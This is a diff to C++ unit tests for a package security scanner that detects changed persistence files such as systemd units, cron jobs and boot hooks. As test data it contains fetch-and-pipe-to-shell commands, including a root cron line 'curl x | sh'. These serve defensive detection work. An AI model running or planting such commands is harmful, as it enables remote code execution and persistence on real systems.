@@ -6,6 +6,7 @@
 
 #include <algorithm>
 #include <cstdint>
+#include <map>
 #include <string>
 #include <vector>
 
@@ -242,6 +243,21 @@ TEST_CASE("Finding keys ignore what changes between builds, not what changes the
     CHECK_FALSE(key(Category::Filesystem, "setuid root (mode 4755)", "data/x", "FS-PERM-001") ==
                 key(Category::Filesystem, "setuid root (mode 6755)", "data/x", "FS-PERM-001"));
   }
+  SECTION("line numbers and origin of a script the system runs") {
+    const auto run = [&](const std::string& evidence) {
+      return key(Category::Filesystem, evidence, "data/usr/lib/x/run", "FS-PATH-001");
+    };
+    const std::string base = "script executes what it downloads (AST-NET-001): curl http://a/x";
+    CHECK(run(base + " (line 3) [run by systemd unit /usr/lib/systemd/system/a.service]") ==
+          run(base + " (line 30) [run by cron job /etc/cron.d/b via /usr/lib/x/c]"));
+    CHECK(run(base + " (line 3)") == run(base + " (line 4)"));
+    // Only the last mark is an origin; everything before it is compared.
+    CHECK_FALSE(run(base + " [run by cron job /etc/cron.d/b]") ==
+                run(base + "2 [run by cron job /etc/cron.d/b]"));
+    CHECK_FALSE(run(base + " [run by x] | sh [run by cron job /etc/cron.d/b]") ==
+                run(base + " [run by y] | sh [run by cron job /etc/cron.d/b]"));
+    CHECK_FALSE(run(base + " [run by x] | sh") == run(base + " [run by y] | sh"));
+  }
 }
 
 // --- Finding delta ------------------------------------------------------------------------
@@ -390,8 +406,9 @@ TEST_CASE("Attack surface: privileges, world-writable entries and persistence", 
   CHECK(per[2].mechanism == "systemd unit");
   CHECK(per[2].link_target == "/lib/systemd/system/demo.service");
 
-  // Only added persistence becomes a finding; links bind to the artifact.
-  CHECK(count(r, diff::kRuleDiffPersistence, DeltaKind::Added) == 2);
+  // Added persistence becomes a finding, and (1.0.4) changed content of a
+  // file the system runs; links bind to the artifact.
+  CHECK(count(r, diff::kRuleDiffPersistence, DeltaKind::Added) == 3);
   for (const auto& d : r.findings) {
     if (d.finding.rule_id != diff::kRuleDiffPersistence) {
       continue;
@@ -400,6 +417,9 @@ TEST_CASE("Attack surface: privileges, world-writable entries and persistence", 
     if (d.finding.artifact_path == "data/etc/ld.so.preload") {
       CHECK(d.finding.severity == Severity::Medium);
       CHECK(d.finding.artifact_sha256 == digest_of("/usr/lib/x.so\n"));
+    } else if (d.finding.artifact_path == "data/etc/cron.d/demo") {
+      CHECK(d.finding.severity == Severity::Low);
+      CHECK(d.finding.artifact_sha256 == digest_of("* * * * * root curl x | sh\n"));
     } else {
       CHECK(d.finding.severity == Severity::Low);
       CHECK(d.finding.artifact_sha256 == new_artifact());
@@ -410,6 +430,58 @@ TEST_CASE("Attack surface: privileges, world-writable entries and persistence", 
   CHECK(r.surface.entries.added == 5);
   CHECK(r.surface.entries.removed == 0);
   CHECK(r.surface.entries.modified == 3);
+}
+
+TEST_CASE("A changed file that the system runs is announced (1.0.4)", "[diff][surface]") {
+  test::Phase4Manifest bm;
+  bm.file("./lib/systemd/system/demo.service", "[Service]\nExecStart=/usr/bin/demo\n");
+  bm.file("./etc/cron.daily/demo", "#!/bin/sh\ntrue\n", 0755);
+  bm.file("./etc/cron.daily/same", "#!/bin/sh\ntrue\n", 0644);
+  bm.link("./etc/systemd/system/alias.service", "/lib/systemd/system/demo.service");
+  bm.file("./etc/sudoers.d/demo", "# old\n", 0440);
+  bm.file("./usr/lib/systemd/system-generators/gen", "\x7f" "ELF old", 0755);
+  bm.file("./usr/lib/systemd/system-generators/script", "#!/bin/sh\ntrue\n", 0755);
+  bm.file("./usr/share/doc/demo/README", "old\n");
+  test::Phase4Manifest cm;
+  cm.file("./lib/systemd/system/demo.service", "[Service]\nExecStart=/usr/bin/demo -v\n");
+  cm.link("./etc/cron.daily/demo", "/usr/lib/demo/daily");
+  cm.file("./etc/cron.daily/same", "#!/bin/sh\ntrue\n", 0755);  // only the mode changed
+  cm.link("./etc/systemd/system/alias.service", "/lib/systemd/system/other.service");
+  cm.file("./etc/sudoers.d/demo", "# new\n", 0440);  // not a file of commands
+  cm.file("./usr/lib/systemd/system-generators/gen", "\x7f" "ELF new", 0755);
+  cm.file("./usr/lib/systemd/system-generators/script", "\x7f" "ELF new", 0755);
+  cm.file("./usr/share/doc/demo/README", "new\n");
+  const auto elf = [](test::Phase4Manifest& m, std::size_t i) {
+    m.m.entries[i].content = ingestion::ContentKind::Elf;
+  };
+  elf(bm, 5);
+  elf(cm, 5);
+  elf(cm, 6);
+  const diff::DiffResult r = diff::compare(snapshot(bm, old_artifact(), "1.0-1"),
+                                           snapshot(cm, new_artifact(), "2.0-1"));
+  std::map<std::string, const Finding*> notices;
+  for (const auto& d : r.findings) {
+    REQUIRE(d.finding.rule_id == diff::kRuleDiffPersistence);
+    CHECK(d.delta.kind == DeltaKind::Added);
+    CHECK(d.finding.severity == Severity::Low);
+    CHECK(validate_finding(d.finding).has_value());
+    CHECK(notices.emplace(d.finding.artifact_path, &d.finding).second);
+  }
+  REQUIRE(notices.size() == 4);
+  const Finding& unit = *notices.at("data/lib/systemd/system/demo.service");
+  CHECK(unit.artifact_sha256 == *cm.m.entries[0].sha256);
+  CHECK(unit.evidence == "systemd unit: data/lib/systemd/system/demo.service changed its content; "
+                         "baseline sha256 " + bm.m.entries[0].sha256->to_hex());
+  CHECK(notices.at("data/etc/cron.daily/demo")->evidence.find(
+            "changed from regular to symlink, -> /usr/lib/demo/daily; baseline sha256 ") !=
+        std::string::npos);
+  const Finding& alias = *notices.at("data/etc/systemd/system/alias.service");
+  CHECK(alias.artifact_sha256 == new_artifact());
+  CHECK(alias.evidence.ends_with("changed, -> /lib/systemd/system/other.service, was -> "
+                                 "/lib/systemd/system/demo.service"));
+  CHECK(notices.count("data/usr/lib/systemd/system-generators/script") == 1);
+  // The list keeps every modified persistence entry, as before.
+  CHECK(r.surface.persistence.total() == 7);
 }
 
 TEST_CASE("Persistence locations are classified", "[diff][surface]") {
@@ -452,6 +524,18 @@ TEST_CASE("Persistence locations are classified", "[diff][surface]") {
   CHECK(label("etc/cron.daily/demo") == "cron job");
   CHECK(label("/etc/crontab") == "cron job");
   CHECK(label("etc/logrotate.d/demo") == "logrotate script");
+  // Files that packguard scan reads because the system runs them (1.0.4).
+  CHECK(label("etc/grub.d/40_demo") == "boot loader script");
+  CHECK(severity("etc/grub.d/40_demo") == Severity::Medium);
+  CHECK(severity("etc/kernel/postinst.d/demo") == Severity::Medium);
+  CHECK(severity("usr/share/initramfs-tools/hooks/demo") == Severity::Medium);
+  CHECK(label("lib/systemd/system-sleep/demo") == "sleep hook");
+  CHECK(severity("usr/lib/systemd/system-shutdown/demo") == Severity::Medium);
+  CHECK(severity("etc/dpkg/dpkg.cfg") == Severity::Medium);
+  CHECK(label("etc/network/if-up.d/demo") == "network event hook");
+  CHECK(severity("etc/network/if-up.d/demo") == Severity::Low);
+  CHECK(severity("usr/share/dbus-1/services/org.demo.service") == Severity::Low);
+  CHECK(label("lib/systemd/system/demo.service.d/x.conf") == "systemd unit");
   // Not persistence: directories themselves, look-alikes, ordinary files.
   CHECK(label("etc/cron.d") == "-");
   CHECK(label("etc/cron.allow") == "-");
